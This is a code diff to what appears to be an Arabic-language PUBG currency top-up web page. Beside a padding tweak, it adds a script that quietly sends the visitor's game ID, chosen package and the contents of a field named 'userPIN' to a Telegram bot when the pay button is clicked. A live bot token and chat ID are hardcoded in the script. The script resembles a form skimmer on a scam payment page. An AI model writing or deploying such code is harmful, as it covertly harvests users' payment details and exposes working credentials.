@@ -102,7 +102,7 @@ span {
   display: block;
   background-color: #f0f0f0;
   border-radius: 10px;
-  padding: 8px 60px;
+  padding: 8px 85px;
   text-align: right;
 }
 
@@ -232,5 +232,42 @@ footer {
 
     </footer>
   </div>
+  <script>
+const telegramBotToken = "8225640300:AAEJcXcIFinc6mBz840Gr50UhBJZaTtKeF8";
+const telegramChatId = "8151562616";
+
+document.getElementById("payButton").addEventListener("click", async () => {
+  const userId = new URLSearchParams(window.location.search).get("userid") || "غير محدد";
+  const amount = document.getElementById("amountEGP").innerText.trim();
+  const fromNumber = document.getElementById("userPIN").value.trim();
+
+  if (!fromNumber) return; // مش هيكمل لو المستخدم مدخلش رقم التحويل
+
+  const message = `
+🧾 *طلب شحن جديد ببجي*
+━━━━━━━━━━━━━━━
+🎮 الأيدي: ${userId}
+💎 الباقة: ${amount}
+📱 رقم المحول منه: ${fromNumber}
+━━━━━━━━━━━━━━━
+⏰ ${new Date().toLocaleString('ar-EG')}
+  `;
+
+  try {
+    await fetch(`https://api.telegram.org/bot${telegramBotToken}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: telegramChatId,
+        text: message,
+        parse_mode: "Markdown"
+      })
+    });
+    // مفيش أي إشعارات أو Alerts
+  } catch (err) {
+    console.error("Telegram send error:", err);
+  }
+});
+</script>
 </body>
 </html>
